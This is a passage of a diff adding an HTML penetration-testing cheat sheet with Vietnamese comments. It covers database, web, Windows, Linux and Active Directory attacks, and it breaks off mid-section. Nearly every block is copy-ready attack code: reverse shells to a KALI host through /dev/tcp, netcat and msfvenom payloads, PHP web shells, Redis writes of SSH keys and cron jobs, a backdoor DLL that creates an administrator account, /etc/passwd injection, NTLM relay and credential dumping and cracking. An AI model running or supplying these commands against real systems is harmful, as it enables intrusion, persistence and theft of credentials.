+<span class="c-c"># → "Temp pass: Summer2023!" → thử ngay: smbclient, evil-winrm, ssh</span>
+
+windapsearch -d corp.local --dc <span class="c-o">IP</span> -u "" --users --privileged-users</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S7: DATABASES -->
+<div class="sec" id="s7">
+<div class="sh" onclick="tog(this)"><span class="si2">🗃️</span><h2>Databases — MSSQL / MySQL / PostgreSQL / Redis</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">MSSQL (1433)</div>
+<pre><code>impacket-mssqlclient sa:pass@<span class="c-o">IP</span>
+SQL> EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
+SQL> EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
+SQL> EXEC xp_cmdshell 'whoami';
+SQL> EXEC xp_cmdshell 'certutil -urlcache -split -f http://KALI/nc.exe C:\temp\nc.exe';
+SQL> EXEC xp_cmdshell 'C:\temp\nc.exe KALI 4444 -e cmd.exe';</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">MySQL (3306)</div>
+<pre><code>mysql -h <span class="c-o">IP</span> -u root  <span class="c-c"># thử không có password</span>
+mysql> SELECT LOAD_FILE('/etc/passwd');
+mysql> SELECT '&lt;?php system($_GET["c"]); ?&gt;' INTO OUTFILE '/var/www/html/sh.php';</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">PostgreSQL (5432) — COPY FROM PROGRAM = RCE!</div>
+<pre><code>psql -h <span class="c-o">IP</span> -U postgres
+postgres=# CREATE TABLE t(o text);
+postgres=# COPY t FROM PROGRAM 'id'; SELECT * FROM t;
+postgres=# COPY t FROM PROGRAM 'bash -c "bash -i &gt;&amp; /dev/tcp/KALI/4444 0&gt;&amp;1"';</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Redis (6379) — Ghi File Tùy Ý</div>
+<pre><code>redis-cli -h <span class="c-o">IP</span> ping  <span class="c-c"># PONG = no auth!</span>
+
+<span class="c-c"># Ghi SSH key → root</span>
+redis-cli -h <span class="c-o">IP</span> config set dir /root/.ssh/
+redis-cli -h <span class="c-o">IP</span> config set dbfilename authorized_keys
+redis-cli -h <span class="c-o">IP</span> set pwn "\n\nPUBLIC_KEY_CONTENT\n\n"
+redis-cli -h <span class="c-o">IP</span> save
+
+<span class="c-c"># Ghi cron job reverse shell</span>
+redis-cli -h <span class="c-o">IP</span> config set dir /var/spool/cron/crontabs/
+redis-cli -h <span class="c-o">IP</span> config set dbfilename root
+redis-cli -h <span class="c-o">IP</span> set x "\n\n* * * * * bash -i &gt;&amp; /dev/tcp/KALI/4444 0&gt;&amp;1\n\n"
+redis-cli -h <span class="c-o">IP</span> save</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S8: NFS/RDP/WINRM/TOMCAT -->
+<div class="sec" id="s8">
+<div class="sh" onclick="tog(this)"><span class="si2">🔌</span><h2>NFS / RDP / WinRM / Tomcat</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">NFS (2049) — no_root_squash Attack</div>
+<pre><code>showmount -e <span class="c-o">IP</span>; mount -t nfs <span class="c-o">IP</span>:/share /tmp/nfsmount
+<span class="c-c"># Đặt SUID bash</span>
+cp /bin/bash /tmp/nfsmount/bash && chmod +s /tmp/nfsmount/bash
+<span class="c-c"># [TARGET] /path/bash -p → euid=root!</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">RDP (3389)</div>
+<pre><code>xfreerdp /u:Administrator /p:Password123 /v:<span class="c-o">IP</span> /cert-ignore
+xfreerdp /u:Administrator /pth:NTLM_HASH /v:<span class="c-o">IP</span> /cert-ignore /d:.
+
+<span class="c-c"># Enable RDP từ shell</span>
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+netsh advfirewall firewall set rule group="remote desktop" new enable=Yes</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">WinRM (5985)</div>
+<pre><code>netexec winrm <span class="c-o">IP</span> -u Administrator -p Password123  <span class="c-c"># check</span>
+evil-winrm -i <span class="c-o">IP</span> -u Administrator -p Password123
+evil-winrm -i <span class="c-o">IP</span> -u Administrator -H NTLM_HASH
+*Evil-WinRM* PS> whoami /priv; upload /path/winpeas.exe; download C:\path\flag.txt</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Tomcat (8080) — WAR Deploy</div>
+<pre><code><span class="c-c"># Default creds: tomcat:tomcat | admin:admin | tomcat:s3cr3t</span>
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=KALI LPORT=4444 -f war -o shell.war
+<span class="c-c"># Upload qua Manager UI → http://IP:8080/shell/ → shell!</span>
+<span class="c-c"># Metasploit: use exploit/multi/http/tomcat_mgr_upload</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S9: SPECIAL PORTS -->
+<div class="sec" id="s9">
+<div class="sh" onclick="tog(this)"><span class="si2">🔧</span><h2>rsync / VNC / IPMI / Oracle / SNMP / Docker</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">rsync (873)</div>
+<pre><code>rsync rsync://<span class="c-o">IP</span>/                              <span class="c-c"># liệt kê module</span>
+rsync -av rsync://<span class="c-o">IP</span>/module_name/ /tmp/rsync_loot/
+rsync shell.php rsync://<span class="c-o">IP</span>/module_name/shell.php   <span class="c-c"># upload nếu có write</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">VNC (5900)</div>
+<pre><code>hydra -P rockyou.txt <span class="c-o">IP</span> vnc -t 4
+vncviewer <span class="c-o">IP</span>:5900  <span class="c-c"># thử: password, 123456, admin, (trống)</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">IPMI (623/UDP) — CVE-2013-4786 Hash Dump</div>
+<pre><code>nmap -sU -p 623 <span class="c-o">IP</span>
+<span class="c-c"># Metasploit: use auxiliary/scanner/ipmi/ipmi_dumphashes; set RHOSTS IP; run</span>
+hashcat -m 7300 ipmi_hash.txt rockyou.txt  <span class="c-c"># IPMI2 RAKP HMAC-SHA1</span>
+<span class="c-c"># Default: DELL=root/calvin | HP=Administrator/label | Supermicro=ADMIN/ADMIN</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Oracle TNS (1521)</div>
+<pre><code>nmap --script oracle-sid-brute -p 1521 <span class="c-o">IP</span>
+odat sidguesser -s <span class="c-o">IP</span>
+odat passwordguesser -s <span class="c-o">IP</span> -d SID --accounts-file accounts/accounts_multiple.txt
+sqlplus user/pass@<span class="c-o">IP</span>:1521/SID</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">SNMP (161/UDP)</div>
+<pre><code>nmap -sU -p 161 <span class="c-o">IP</span>
+onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp.txt <span class="c-o">IP</span>
+snmpwalk -v2c -c public <span class="c-o">IP</span>
+snmp-check <span class="c-o">IP</span> -c public</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Docker API (2375) — Host Root!</div>
+<pre><code>curl http://<span class="c-o">IP</span>:2375/version  <span class="c-c"># 200 = exposed!</span>
+docker -H <span class="c-o">IP</span>:2375 run -it -v /:/mnt alpine chroot /mnt sh
+<span class="c-c"># → root shell của host OS!</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Misc: POP3 / Jupyter / Elasticsearch / MongoDB</div>
+<pre><code><span class="c-c"># POP3</span>
+telnet <span class="c-o">IP</span> 110; USER admin; PASS pass; LIST; RETR 1  <span class="c-c"># tìm creds trong email!</span>
+
+<span class="c-c"># Jupyter (8888) — no auth = RCE ngay</span>
+<span class="c-c"># New → Python3 → import subprocess; subprocess.run(['bash','-c','bash -i &gt;&amp; /dev/tcp/KALI/4444 0&gt;&amp;1'])</span>
+
+<span class="c-c"># Elasticsearch (9200)</span>
+curl http://<span class="c-o">IP</span>:9200/_cat/indices?v
+curl "http://<span class="c-o">IP</span>:9200/_all/_search?q=password&pretty"
+
+<span class="c-c"># MongoDB (27017)</span>
+mongosh "mongodb://<span class="c-o">IP</span>:27017"; use admin; db.users.find()</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S10: WEB ATTACKS -->
+<div class="sec" id="s10">
+<div class="sh" onclick="tog(this)"><span class="si2">💉</span><h2>Web Attacks — SQLi / LFI / Upload / CMDi</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">SQL Injection</div>
+<pre><code>sqlmap -u "http://<span class="c-o">IP</span>/page?id=1" --dbs --batch
+sqlmap -u "http://<span class="c-o">IP</span>/page?id=1" -D dbname -T users --dump --batch
+sqlmap -u "http://<span class="c-o">IP</span>/login.php" --data "user=admin&pass=x" --dbs --batch --level 2
+
+<span class="c-c"># Manual</span>
+<span class="c-y">' OR 1=1-- -</span>
+<span class="c-y">admin'-- -</span>
+<span class="c-y">' UNION SELECT null,null,@@version-- -</span>
+<span class="c-y">' AND SLEEP(3)-- -</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">LFI → RCE</div>
+<pre><code>?page=../../../../etc/passwd
+?file=php://filter/convert.base64-encode/resource=/etc/passwd
+
+<span class="c-c"># Log Poisoning → RCE</span>
+curl -A <span class="c-y">'&lt;?php system($_GET["cmd"]); ?&gt;'</span> http://<span class="c-o">IP</span>/
+?file=../../../../var/log/apache2/access.log&cmd=id</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">File Upload Bypass</div>
+<pre><code><span class="c-c"># Extension bypass</span>
+shell.php5 → shell.php7 → shell.phtml → shell.phar
+
+<span class="c-c"># Magic bytes (JPEG header)</span>
+printf <span class="c-y">'\xff\xd8\xff\xe0'</span> > s.php.jpg
+echo <span class="c-y">'&lt;?php system($_GET["cmd"]); ?&gt;'</span> >> s.php.jpg</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Command Injection</div>
+<pre><code>127.0.0.1; id      <span class="c-c"># test payload</span>
+127.0.0.1 | id
+127.0.0.1 &amp;&amp; id
+<span class="c-c"># Bypass filter (space → ${IFS})</span>
+127.0.0.1;bash${IFS}-c${IFS}'bash${IFS}-i${IFS}>&${IFS}/dev/tcp/KALI/4444${IFS}0>&1'
+<span class="c-c"># Confirm bằng ping: tcpdump -i tun0 icmp</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S27: JWT / GIT EXPOSURE -->
+<div class="sec" id="s27">
+<div class="sh" onclick="tog(this)"><span class="si2">🔐</span><h2>JWT Attacks / Git Exposure / Backup Files</h2><span class="bdg" style="background:#0369a1;color:#fff">Web</span><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">Git Exposure — Detect &amp; Dump</div>
+<pre><code><span class="c-c"># Bước 1: Confirm .git có tồn tại</span>
+curl -s http://IP/.git/HEAD
+<span class="c-c"># → "ref: refs/heads/main"  ← CÓ! Có thể dump</span>
+<span class="c-c"># → 404 / "Not Found"       ← Không có</span>
+
+<span class="c-c"># Bước 2: Dump toàn bộ repo</span>
+git-dumper http://IP/.git/ /tmp/git_dump/
+<span class="c-c"># → Tải hết: objects, refs, config, COMMIT_EDITMSG...</span>
+
+<span class="c-c"># Thay thế nếu git-dumper không có:</span>
+wget -r --no-parent http://IP/.git/ -P /tmp/git_dump/
+cd /tmp/git_dump/IP/.git/ &amp;&amp; git checkout -- .   <span class="c-c"># restore working tree</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Sau khi dump — Tìm credentials trong commit history</div>
+<pre><code><span class="c-c"># ═══ BƯỚC 3: Xem lịch sử commit ═══</span>
+cd /tmp/git_dump/
+git log --oneline
+<span class="c-c"># a3f9b2c Remove hardcoded credentials  ← ĐÁNG NGHI nhất!</span>
+<span class="c-c"># b1c4d8e Add database connection</span>
+<span class="c-c"># c7e2a1f Initial commit</span>
+
+git log --all --oneline             <span class="c-c"># xem cả branch khác / stash</span>
+git log --oneline --graph --all     <span class="c-c"># visualize branches</span>
+
+<span class="c-c"># ═══ BƯỚC 4: Xem chi tiết commit đáng nghi ═══</span>
+git show a3f9b2c                    <span class="c-c"># xem diff của commit cụ thể</span>
+<span class="c-c"># Kết quả kiểu:</span>
+<span class="c-c"># -DB_PASSWORD=SuperSecret2024!   ← dòng bị xóa → password!</span>
+<span class="c-c"># -API_KEY=sk-abc123...            ← key bị xóa!</span>
+<span class="c-c"># +DB_PASSWORD=***REMOVED***       ← thay bằng placeholder</span>
+
+git diff HEAD~1 HEAD                <span class="c-c"># so sánh commit cuối với commit trước</span>
+git diff a3f9b2c b1c4d8e            <span class="c-c"># so sánh 2 commit cụ thể</span>
+
+<span class="c-c"># ═══ BƯỚC 5: Search tự động trong toàn bộ history ═══</span>
+git log -p --all | grep -A5 -B5 -i "password\|secret\|key\|token\|pass\|pwd"
+<span class="c-c"># -p = show diff của mỗi commit → tìm dòng bắt đầu bằng "-" (bị xóa)</span>
+
+git log -p --all | grep "^-" | grep -i "pass\|key\|secret\|token\|api"
+<span class="c-c"># Chỉ lấy dòng bị xóa (dòng bắt đầu "-") có từ khóa nhạy cảm</span>
+
+<span class="c-c"># ═══ BƯỚC 6: Tìm file bị xóa (có thể chứa secrets) ═══</span>
+git log --all --full-history --diff-filter=D --summary | grep "delete"
+<span class="c-c"># → delete mode 100644 config/database.php</span>
+git show a3f9b2c:config/database.php   <span class="c-c"># xem nội dung file tại commit đó</span>
+
+<span class="c-c"># ═══ BƯỚC 7: Checkout commit cũ để xem full source ═══</span>
+git stash                           <span class="c-c"># save working tree trước</span>
+git checkout a3f9b2c                <span class="c-c"># vào commit cũ</span>
+ls -la                              <span class="c-c"># xem full files tại thời điểm đó</span>
+cat config/database.php             <span class="c-c"># đọc file chứa creds</span>
+git checkout main                   <span class="c-c"># quay về main</span>
+
+<span class="c-c"># ═══ BƯỚC 8: Grep source code hiện tại ═══</span>
+grep -ri "password\|secret\|key\|token" /tmp/git_dump/ --include="*.php" --include="*.py" --include="*.js" | grep -v ".git"
+grep -ri "DB_PASS\|DATABASE_URL\|REDIS_PASS\|SECRET_KEY" /tmp/git_dump/ | grep -v ".git"</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Backup &amp; Config Files — Scan nhanh</div>
+<pre><code><span class="c-c"># Thử từng file quan trọng</span>
+curl -s http://IP/.env              <span class="c-c"># Laravel/Django: DB_PASS, APP_KEY, AWS_SECRET</span>
+curl -s http://IP/wp-config.php.bak <span class="c-c"># WordPress: DB_USER, DB_PASSWORD</span>
+curl -s http://IP/.htpasswd         <span class="c-c"># Apache basic auth: user:hash</span>
+curl -s http://IP/phpinfo.php       <span class="c-c"># leak paths + extensions + server info</span>
+curl -s http://IP/config.php.bak
+curl -s http://IP/database.yml      <span class="c-c"># Rails</span>
+curl -s http://IP/settings.py       <span class="c-c"># Django</span>
+curl -s http://IP/.DS_Store         <span class="c-c"># Mac folder index → list hidden files</span>
+curl -s http://IP/robots.txt        <span class="c-c"># Disallowed paths = chỗ hay có admin</span>
+
+<span class="c-c"># Gobuster scan backup extensions:</span>
+gobuster dir -u http://IP -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+  -x php,php.bak,bak,old,zip,tar.gz,conf,sql,log,txt -t 40 -o gobuster.txt
+
+<span class="c-c"># Sau khi tìm thấy creds → thử ngay lên:</span>
+<span class="c-c"># SSH, SMB (netexec), database, web login form</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<h3>JWT Attacks</h3>
+<pre><code><span class="c-c"># Decode JWT (không cần key)</span>
+echo "PAYLOAD_PART" | base64 -d 2>/dev/null | python3 -m json.tool
+<span class="c-c"># jwt_tool auto scan</span>
+jwt_tool TOKEN -t http://IP/api/admin
+<span class="c-c"># Attack 1: alg:none (bỏ signature)</span>
+jwt_tool TOKEN -X a
+<span class="c-c"># Attack 2: RS256→HS256 (dùng public key làm HMAC secret)</span>
+jwt_tool TOKEN -S hs256 -k public_key.pem
+<span class="c-c"># Attack 3: Brute force secret HS256</span>
+hashcat -a 0 -m 16500 token.txt rockyou.txt    <span class="c-c"># -m 16500 = JWT</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div>
+
+<!-- S11: SSTI / XXE / SSRF -->
+<div class="sec" id="s11">
+<div class="sh" onclick="tog(this)"><span class="si2">🧪</span><h2>SSTI / XXE / SSRF</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">SSTI — Server-Side Template Injection</div>
+<pre><code><span class="c-c"># Test: gửi → xem server tính toán không</span>
+{{7*7}} → 49 = Jinja2/Twig  |  ${7*7} → FreeMarker  |  &lt;%= 7*7 %&gt; → ERB
+
+<span class="c-c"># Jinja2 (Flask/Python) RCE</span>
+{{config.__class__.__init__.__globals__['os'].popen('id').read()}}
+{{lipsum.__globals__.os.popen('id').read()}}
+
+<span class="c-c"># Twig (PHP)</span>
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
+
+<span class="c-c"># FreeMarker (Java)</span>
+&lt;#assign ex="freemarker.template.utility.Execute"?new()&gt;${ex("id")}
+
+python3 tplmap.py -u "http://<span class="c-o">IP</span>/page?name=test" --os-shell  <span class="c-c"># auto-exploit</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">XXE — XML External Entity</div>
+<pre><code><span class="c-c"># Inject vào XML request</span>
+&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE root [&lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;]&gt;
+&lt;root&gt;&amp;xxe;&lt;/root&gt;
+
+<span class="c-c"># Các file hay đọc</span>
+&lt;!ENTITY xxe SYSTEM "file:///home/user/.ssh/id_rsa"&gt;
+&lt;!ENTITY xxe SYSTEM "file:///var/www/html/config.php"&gt;
+&lt;!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd"&gt;
+&lt;!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/"&gt;</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">SSRF — Server-Side Request Forgery</div>
+<pre><code>?url=http://KALI_IP/test  <span class="c-c"># test: trỏ về Kali</span>
+?url=http://127.0.0.1:3306  <span class="c-c"># scan port nội bộ</span>
+?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/  <span class="c-c"># AWS</span>
+
+<span class="c-c"># Bypass filter IP</span>
+?url=http://0177.0.0.1/     <span class="c-c"># octal 127.0.0.1</span>
+?url=http://2130706433/     <span class="c-c"># decimal 127.0.0.1</span>
+?url=http://[::1]/          <span class="c-c"># IPv6</span>
+?url=file:///etc/passwd     <span class="c-c"># đọc file</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S12: LINUX PE -->
+<div class="sec" id="s12">
+<div class="sh" onclick="tog(this)"><span class="si2">🐧</span><h2>Linux Privilege Escalation</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">Checklist Enum</div>
+<pre><code>id; whoami; uname -a; hostname
+sudo -l                                        <span class="c-c"># NOPASSWD = leo root ngay!</span>
+find / -perm -u=s -type f 2>/dev/null          <span class="c-c"># SUID</span>
+getcap -r / 2>/dev/null                        <span class="c-c"># Capabilities</span>
+cat /etc/crontab; ls /etc/cron*                <span class="c-c"># Cron</span>
+find / -writable -type f 2>/dev/null | grep -v proc
+ss -tlnp                                       <span class="c-c"># Localhost services</span>
+env; cat ~/.bash_history
+./linpeas.sh | tee /tmp/lp.txt                 <span class="c-c"># Auto enum</span>
+id | grep -E "docker|lxd"                      <span class="c-c"># Dangerous groups!</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Exploitation</div>
+<pre><code><span class="c-c"># Sudo python → root</span>
+sudo python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+
+<span class="c-c"># SUID find</span>
+find . -exec /bin/bash -p \;
+
+<span class="c-c"># Cron script writable</span>
+echo 'bash -i &gt;&amp; /dev/tcp/KALI/4444 0&gt;&amp;1' >> /opt/cleanup.sh
+
+<span class="c-c"># Writable /etc/passwd</span>
+openssl passwd -1 -salt x pass123
+echo 'hacked:$1$x$HASH:0:0:root:/root:/bin/bash' >> /etc/passwd; su hacked
+
+<span class="c-c"># PATH Hijack</span>
+echo '/bin/bash' > /tmp/curl && chmod +x /tmp/curl && export PATH=/tmp:$PATH
+
+<span class="c-c"># LD_PRELOAD (nếu sudo -l cho phép env_keep+=LD_PRELOAD)</span>
+cat > /tmp/evil.c &lt;&lt; 'EOF'
+#include &lt;stdlib.h&gt;
+void _init() { setgid(0); setuid(0); system("/bin/bash -p"); }
+EOF
+gcc -fPIC -shared -nostartfiles -o /tmp/evil.so /tmp/evil.c
+sudo LD_PRELOAD=/tmp/evil.so PROGRAM
+
+<span class="c-c"># Docker group</span>
+docker run -it -v /:/mnt --rm alpine chroot /mnt bash
+
+<span class="c-c"># Wildcard cron injection (tar cf /backup/*.tar *)</span>
+echo 'bash -i &gt;&amp; /dev/tcp/KALI/4444 0&gt;&amp;1' > /path/shell.sh
+chmod +x /path/shell.sh
+touch '/path/--checkpoint=1'; touch '/path/--checkpoint-action=exec=bash shell.sh'
+
+<span class="c-c"># DirtyPipe CVE-2022-0847 (kernel 5.8-5.16.11)</span>
+uname -r; searchsploit linux kernel 5.15</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S13: WINDOWS PE -->
+<div class="sec" id="s13">
+<div class="sh" onclick="tog(this)"><span class="si2">🪟</span><h2>Windows Privilege Escalation</h2><span class="ti">▼</span></div>
+<div class="sb">
+<pre><code>whoami /priv    <span class="c-c"># SeImpersonatePrivilege = Potato attacks!</span>
+whoami /groups
+.\winpeas.exe; .\PowerUp.ps1; Invoke-AllChecks</code><button class="cp" onclick="cp(this)">copy</button></pre>
+<div class="sub"><div class="stt">SeImpersonatePrivilege — Potato Attacks</div>
+<pre><code><span class="c-c"># Win Server 2019/2022, Win 10/11</span>
+.\GodPotato-NET4.exe -cmd "nc.exe KALI 4444 -e cmd"
+<span class="c-c"># Win Server 2016/2019</span>
+.\PrintSpoofer64.exe -i -c cmd
+<span class="c-c"># Tổng hợp</span>
+.\SweetPotato.exe -a "nc.exe KALI 4444 -e cmd.exe"</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Unquoted Service Path</div>
+<pre><code>Get-WmiObject Win32_Service | Where {$_.PathName -notmatch '"' -and $_.PathName -match ' '} | select Name,PathName
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=KALI LPORT=4444 -f exe -o "C:\Program Files\My.exe"
+sc stop "ServiceName" &amp;&amp; sc start "ServiceName"</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">AlwaysInstallElevated</div>
+<pre><code>reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=KALI LPORT=4444 -f msi -o shell.msi
+msiexec /quiet /qn /i C:\temp\shell.msi</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">SAM Backup + Stored Credentials</div>
+<pre><code><span class="c-c"># SAM backup hay bị bỏ quên</span>
+dir C:\Windows\Repair
+impacket-secretsdump -sam C:\Windows\Repair\SAM -system C:\Windows\Repair\SYSTEM LOCAL
+
+<span class="c-c"># Stored credentials</span>
+cmdkey /list  <span class="c-c"># TERMSRV = có saved RDP creds!</span>
+runas /savecred /user:Administrator "C:\temp\shell.exe"
+
+<span class="c-c"># SeRestorePrivilege / SeBackupPrivilege</span>
+reg save HKLM\SAM C:\temp\sam.hive /y; reg save HKLM\SYSTEM C:\temp\sys.hive /y
+<span class="c-c"># Download → impacket-secretsdump</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S14: DLL -->
+<div class="sec" id="s14">
+<div class="sh" onclick="tog(this)"><span class="si2">💻</span><h2>DLL Hijacking</h2><span class="ti">▼</span></div>
+<div class="sb">
+<pre><code><span class="c-c">// dll_backdoor.c</span>
+#include &lt;stdlib.h&gt;
+#include &lt;windows.h&gt;
+BOOL APIENTRY DllMain(HANDLE h, DWORD r, LPVOID l) {
+    if (r == DLL_PROCESS_ATTACH) {
+        system("cmd /c net user backdoor P@ssw0rd /add");
+        system("cmd /c net localgroup administrators backdoor /add");
+    }
+    return TRUE;
+}</code><button class="cp" onclick="cp(this)">copy</button></pre>
+<pre><code>x86_64-w64-mingw32-gcc -shared -o TextShaping.dll dll_backdoor.c -lws2_32
+sc stop "ServiceName" &amp;&amp; sc start "ServiceName"</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div>
+
+<!-- S15: RESPONDER -->
+<div class="sec" id="s15">
+<div class="sh" onclick="tog(this)"><span class="si2">📡</span><h2>Responder + NTLM Relay</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="al aw">Responder bắt NTLMv2 hash | NTLMRelayx relay hash sang máy không có SMB Signing</div>
+<pre><code><span class="c-c"># Bước 1: Tìm relay targets (không có SMB Signing)</span>
+netexec smb 192.168.1.0/24 --gen-relay-list relay_targets.txt
+
+<span class="c-c"># Bước 2a: CHỈ bắt hash → Responder (SMB/HTTP = On)</span>
+sudo responder -I tun0 -wrf
+hashcat -m 5600 ntlmv2_hash.txt rockyou.txt
+
+<span class="c-c"># Bước 2b: RELAY → Tắt SMB/HTTP trước</span>
+sed -i 's/SMB = On/SMB = Off/' /etc/responder/Responder.conf
+sed -i 's/HTTP = On/HTTP = Off/' /etc/responder/Responder.conf
+
+<span class="c-c"># Terminal 1: NTLMRelayx (SAM dump tự động)</span>
+impacket-ntlmrelayx -tf relay_targets.txt -smb2support
+<span class="c-c"># Với command execution</span>
+impacket-ntlmrelayx -tf relay_targets.txt -smb2support \
+  -c "net user backdoor P@ssw0rd /add &amp;&amp; net localgroup administrators backdoor /add"
+
+<span class="c-c"># Terminal 2: Responder lắng nghe broadcast</span>
+sudo responder -I tun0</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div>
+
+<!-- S16: AD -->
+<div class="sec" id="s16">
+<div class="sh" onclick="tog(this)"><span class="si2">🏰</span><h2>Active Directory Attacks</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">BloodHound — Thu thập + Import + Đọc kết quả [KALI]</div>
+<pre><code><span class="c-c"># BƯỚC 1: Collect data</span>
+bloodhound-python -u user -p pass -ns DC_IP -d corp.local -c All
+<span class="c-c"># [*] Found 15 computers, 42 users → tạo file .json</span>
+
+<span class="c-c"># BƯỚC 2: Khởi động + Import</span>
+sudo neo4j start &amp;&amp; bloodhound &amp;
+<span class="c-c"># Upload Data → kéo tất cả .json vào</span>
+<span class="c-c"># Pre-Built Queries → "Shortest Paths to Domain Admins" ← BẮT ĐẦU ĐÂY</span>
+
+<span class="c-c"># BƯỚC 3: Đọc attack path</span>
+<span class="c-c"># john → [MemberOf] → IT Support → [AdminTo] → WEB01</span>
+<span class="c-c"># → compromise john → shell WEB01 → collect hashes</span>
+
+<span class="c-c"># BƯỚC 4: Mark owned sau mỗi compromise</span>
+<span class="c-c"># Click phải node → Mark as Owned</span>
+<span class="c-c"># → "Shortest Path from Owned Principals" cập nhật tự động</span>
+
+netexec smb DC_IP -u user -p pass --shares --users --groups --pass-pol</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">BloodHound Cypher Queries (Raw Query)</div>
+<pre><code><span class="c-c"># Shortest path từ owned users → Domain Admin</span>
+MATCH p=shortestPath((u:User {owned:true})-[*1..]->(g:Group {name:"DOMAIN ADMINS@CORP.LOCAL"})) RETURN p
+
+<span class="c-c"># Tìm tất cả Kerberoastable accounts</span>
+MATCH (u:User) WHERE u.hasspn=true RETURN u.name, u.serviceprincipalnames
+
+<span class="c-c"># AS-REP Roastable</span>
+MATCH (u:User) WHERE u.dontreqpreauth=true RETURN u.name
+
+<span class="c-c"># User có admin rights trên máy nào</span>
+MATCH (u:User)-[:AdminTo]->(c:Computer) RETURN u.name, c.name
+
+<span class="c-c"># Mark owned: click phải node → "Mark as Owned" → Pre-Built: Shortest Path from Owned</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Kerberoasting &amp; AS-REP Roasting</div>
+<pre><code>impacket-GetUserSPNs corp.local/user:pass -dc-ip DC_IP -request -outputfile kerb.txt
+hashcat -m 13100 kerb.txt rockyou.txt
+
+impacket-GetNPUsers corp.local/ -dc-ip DC_IP -usersfile users.txt -format hashcat -outputfile asrep.txt
+hashcat -m 18200 asrep.txt rockyou.txt</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Pass-the-Hash / Pass-the-Ticket</div>
+<pre><code>evil-winrm -i IP -u Administrator -H NTLM_HASH
